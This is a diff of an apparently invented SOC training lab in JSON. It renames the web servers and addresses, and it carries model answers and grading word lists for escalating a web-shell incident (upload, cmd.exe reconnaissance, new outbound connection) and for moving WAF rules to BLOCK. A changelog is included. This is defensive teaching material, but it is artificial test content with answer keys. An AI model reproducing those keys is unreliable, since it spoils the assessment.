@@ -2144,7 +2276,7 @@
      },
      {
       "type": "table",
-      "title": "Netflow from AMN-WEB-01, 01:00-02:00 UTC",
+      "title": "Netflow from BUD-WEB-11, 01:00-02:00 UTC",
       "h": [
        "Time",
        "Source",
@@ -2157,8 +2289,8 @@
       "r": [
        [
         "01:20:14",
-        "10.50.1.21 (AMN-WEB-01)",
-        "10.50.2.5 (SQL-01)",
+        "10.39.31.21 (BUD-WEB-11)",
+        "10.39.32.5 (SQL-01)",
         "1433",
         "41,220",
         "310,884",
@@ -2166,7 +2298,7 @@
        ],
        [
         "01:54:41",
-        "10.50.1.21 (AMN-WEB-01)",
+        "10.39.31.21 (BUD-WEB-11)",
         "198.51.100.77",
         "443",
         "18,204",
@@ -2178,7 +2310,7 @@
     ],
     "must": [
      [
-      "AMN-WEB-01"
+      "BUD-WEB-11"
      ],
      [
       "cover_resize.aspx"
@@ -2214,7 +2346,7 @@
       "upload"
      ]
     ],
-    "model": "Escalation to IR: true positive, high confidence, web shell through an unrestricted upload on AMN-WEB-01. Timeline (UTC): 01:48:12 POST /api/gallery/upload from 203.0.113.45 returned 200 and cover_resize.aspx appeared in the uploads folder; the WAF rule UPLOAD-SCRIPT-01 was in MONITOR mode, so it was not blocked. 01:48:51 the file was requested. 01:49:20, 01:50:03 and 01:53:10 w3wp.exe (PID 3844) spawned cmd.exe running whoami, ipconfig /all and net user. 01:54:41 AMN-WEB-01 connected to 198.51.100.77:443, a first for this host. Evidence: I have hashed the file and preserved a copy and the logs; do not delete it. Ask: contain AMN-WEB-01, close the upload path, and move UPLOAD-SCRIPT-01 to BLOCK.",
+    "model": "Escalation to IR: true positive, high confidence, web shell through an unrestricted upload on BUD-WEB-11. Timeline (UTC): 01:48:12 POST /api/gallery/upload from 203.0.113.45 returned 200 and cover_resize.aspx appeared in the uploads folder; the WAF rule UPLOAD-SCRIPT-01 was in MONITOR mode, so it was not blocked. 01:48:51 the file was requested. 01:49:20, 01:50:03 and 01:53:10 w3wp.exe (PID 3844) spawned cmd.exe running whoami, ipconfig /all and net user. 01:54:41 BUD-WEB-11 connected to 198.51.100.77:443, a first for this host. Evidence: I have hashed the file and preserved a copy and the logs; do not delete it. Ask: contain BUD-WEB-11, close the upload path, and move UPLOAD-SCRIPT-01 to BLOCK.",
     "o": "Done when: Incident Response could act on your packet without opening a single log: verdict, timeline in UTC, evidence state and what you ask of them.",
     "help": {
      "why": "An escalation is read at once by someone busy. Anything they must re-derive from the logs is time the attacker keeps.",
@@ -2309,11 +2441,11 @@
     "kind": "write",
     "pts": 15,
     "min_words": 50,
-    "t": "Write the WAF mode finding for the web team, who fear blocking real readers and editors. Go rule by rule, using the rule names from the table: say which can move to BLOCK now and what that would cost real users, and which need an exclusion or an allowlist first, and what to exclude or allow.",
+    "t": "Write the WAF mode finding for the web team, who fear blocking real visitors and web editors. Go rule by rule, using the rule names from the table: say which can move to BLOCK now and what that would cost real users, and which need an exclusion or an allowlist first, and what to exclude or allow.",
     "data": [
      {
       "type": "table",
-      "title": "WAF rules involved last night",
+      "title": "WAF rules involved in the last shift",
       "h": [
        "Rule",
        "Mode",
@@ -2337,12 +2469,12 @@
         "SQLI-GENERIC-02",
         "MONITOR",
         "37, all on /cms/articles/save",
-        "Editors write about SQL in articles"
+        "Web editors write about SQL in articles"
        ],
        [
         "SCANNER-UA-01",
         "MONITOR",
-        "41, all from 10.50.9.15",
+        "41, all from 10.39.9.15",
         "Weekly approved scan"
        ],
        [
@@ -2377,7 +2509,8 @@
       "editors",
       "users",
       "genuine",
-      "real"
+      "real",
+      "visitors"
      ],
      [
       "allowlist",
@@ -2397,12 +2530,12 @@
       "SQLI-GENERIC-02"
      ]
     ],
-    "model": "Finding: all six rules are in MONITOR, so none of last night's attacks was stopped. Move UPLOAD-SCRIPT-01 and JNDI-LOOKUP-01 to BLOCK now: in 30 days neither matched a single legitimate request, so blocking costs no readers or editors anything, and UPLOAD-SCRIPT-01 would have stopped the web shell. Move SCANNER-UA-01 to BLOCK with an allowlist for the approved scanner 10.50.9.15. Move SQLI-GENERIC-02 to BLOCK only after excluding /cms/articles/save, where editors write about SQL; that keeps the newsroom working and still blocks the public pages. STRUTS-OGNL-01 and ADMIN-PROBE-01 also matched nothing legitimate and can move to BLOCK at the same time. Review the blocked-request log for a week after each change.",
+    "model": "Finding: all six rules are in MONITOR, so none of the last shift's attacks was stopped. Move UPLOAD-SCRIPT-01 and JNDI-LOOKUP-01 to BLOCK now: in 30 days neither matched a single legitimate request, so blocking costs no visitors or web editors anything, and UPLOAD-SCRIPT-01 would have stopped the web shell. Move SCANNER-UA-01 to BLOCK with an allowlist for the approved scanner 10.39.9.15. Move SQLI-GENERIC-02 to BLOCK only after excluding /cms/articles/save, where web editors write about SQL; that keeps their work moving and still blocks the public pages. STRUTS-OGNL-01 and ADMIN-PROBE-01 also matched nothing legitimate and can move to BLOCK at the same time. Review the blocked-request log for a week after each change.",
     "o": "Done when: the web team has a rule-by-rule recommendation, each backed by a number from the table, that answers their fear directly.",
     "help": {
      "why": "A finding that ignores the other team's worry gets ignored. Showing the cost of each change in their own terms is what gets a rule moved.",
      "h1": "The web team's fear is a number in the table. Find it for each rule.",
-     "h3": "Go rule by rule. For each, read how many real requests it matched in 30 days and what the note says about them. Where the count is zero, changing the mode costs nobody anything: say so, and name the rules that would have stopped last night's two real events. Where the count is not zero, say who or what matched and how to carve that out before the mode changes. End with how the change will be watched. Use the rule names exactly."
+     "h3": "Go rule by rule. For each, read how many real requests it matched in 30 days and what the note says about them. Where the count is zero, changing the mode costs nobody anything: say so, and name the rules that would have stopped the last shift's two real events. Where the count is not zero, say who or what matched and how to carve that out before the mode changes. End with how the change will be watched. Use the rule names exactly."
     },
     "src": [
      {
@@ -2477,7 +2610,7 @@
  },
  "written": [
   "The 30-alert queue for Lab 1.9: the chapter names the dataset (media-waf-30) but supplies none, and the platform has no query tool, so the 30 alerts are given as 3 weather groups (18, 5 and 2 alerts) and 5 single alerts. The groups follow the cold open (scanner strings, a framework the site does not run, admin probes that returned 404); counts are adjusted so that 30 includes the three real events and two decoys.",
-  "Hosts and logs: AMN-WEB-01 (IIS, ASP.NET portal and upload API) and AMN-WEB-02 (nginx and Tomcat), WAF rule names, IIS and nginx lines, Sysmon rows and netflow, written for the platform. The web shell event follows the chapter's worked example shape (upload 200 in MONITOR, file requested 39 seconds later, w3wp.exe spawning cmd.exe three times, first-ever egress) but with a different file name and addresses. All external addresses use documentation ranges.",
+  "Hosts and logs: BUD-WEB-11 (IIS, ASP.NET portal and upload API) and BUD-WEB-12 (nginx and Tomcat), WAF rule names, IIS and nginx lines, Sysmon rows and netflow, written for the platform. The web shell event follows the chapter's worked example shape (upload 200 in MONITOR, file requested 39 seconds later, w3wp.exe spawning cmd.exe three times, first-ever egress) but with a different file name and addresses. All external addresses use documentation ranges.",
   "The three real events: the web shell (success), a failed SQL injection against an applicable article page (400, no follow-on), and a Log4j-style JNDI header on the search service (200, callback to a first-ever destination, vulnerable version in the SBOM). The chapter says the third is subtle without saying how. Two decoys were added so the lab has non-true-positive verdicts: an approved internal scanner (benign true positive) and an editor's article containing SQL text (false positive).",
   "Task 1 (triage all 30 in 90 minutes) became a pick of what to aggregate; the timer cannot run on the platform. Task 4 (WAF memo) is a write step; the rule table with its 30-day legitimate-match counts is invented for the lab. Points: weather 20 (12, 4, 4), three real events 40 (16, 10, 14), reconstruction and evidence 25 (8, 7, 10), WAF memo 15. The web shell verdict is critical; the lab has no way to delete a file, so the delete fail is covered by the pick on step 8.",
   "Desk build (15 Dec 2026): a 'Show me how' guide on all 10 steps. Step 1: the admin-probe group G3 (2 alerts) became the single alert WAF-2203 (2 requests) and G1 went from 18 to 19 alerts, so the weather is no longer exactly the three 'G' rows and the total stays 30 (25 weather, 5 survivors); option, table row and 'why' rewritten to match. Step 6: a vulnerability-register sentence (CVE-2021-44228, Log4j 2 before 2.15.0) added to the software note so the version means something to a new analyst, and the two netflow rows put in time order. Step 7: second label reworded to 'Parent process of the three cmd.exe shells', more accepted forms, instruction says the form of the answers. Step 8: four wrong options rewritten as mistakes a junior makes (delete, watch, reboot, request the file), 'why' covers each. Steps 9 and 10: instructions now ask for everything the check looks for, word groups widened with the synonyms a good answer uses, and the step 10 model answer names the two remaining rules.",
@@ -2488,6 +2621,8 @@
   "Repair round (23 Dec 2026): hints and Read first lines for steps 1, 2, 3, 6 and 8 made generic; step 1 option for WAF-2219 no longer calls it a scanner; step 8 practice options evened in length, one wrong option now informs the team and acts first, and the 'who decides' wording is gone from the practice and cards. No key, order or points changed. Written by the platform; not reviewed by a practising SOC analyst.",
   "23 Dec 2026, typed search (docs/TASKS.md section 8), written by the platform and not reviewed by a practising SOC analyst. Step 1 changed from ticking grouped items to a search the learner types and runs: same step number, same 12 points, same answer (the 19 no-parameter alerts, the 5 Struts alerts and WAF-2203 are the weather; 25 of 30, as the Inbox reply says). It is now all or nothing, where each right tick earned a share. The grouped table of 8 items became a table of the 30 alerts, one row each (WAF-2201 to WAF-2230): the six named alerts keep their rule, target, source, response and size, and the other 24 are the old G1 and G2 rows written out, with invented alert numbers, nine external sources for the 19 and three for the 5, and page sizes of about 41 KB. The WAF mode moved from a column to the table's title. The note that the four pages take no parameters and what a normal visit and the not-found page return moved from the table into the instruction. Task text changed to match: card.do and card.read. Guide and practice item rewritten for a typed search, on a mail gateway table.",
   "Added one reading paragraph on an AI threat or AI tool, for a SOC practitioner to check: written for the 24 December 2026 upgrade, not from the source chapter.",
-  "Chapter diagram, and the wrong-statement lists on the write steps, written for the platform; charts restate times already in the step's evidence."
+  "Chapter diagram, and the wrong-statement lists on the write steps, written for the platform; charts restate times already in the step's evidence.",
+  "24 Dec 2026, one of the learner's own two clients: the site under attack is now the client's own public website and not a news portal, so the task is true for all three enterprise clients. Editor, reader and newsroom facts became web editor, visitor and office ones, the harmless search became 'annual report', and the internal addresses moved into the client's own plan (10.39.x). The check on step 10 also takes 'visitors'. No question, option, right answer, points, times or step order changed. Names follow orgs/V1-C09.json.",
+  "Review fixes, 24 Dec 2026: the alerts are the last shift's, 00:00 to 05:30 UTC, and not \"overnight\", because those hours are the office day in Bengaluru. The two web servers are BUD-WEB-11 and BUD-WEB-12 (were AMN-WEB-01 and 02): the client's card already has an Ubuntu bud-web-01."
  ]
 }
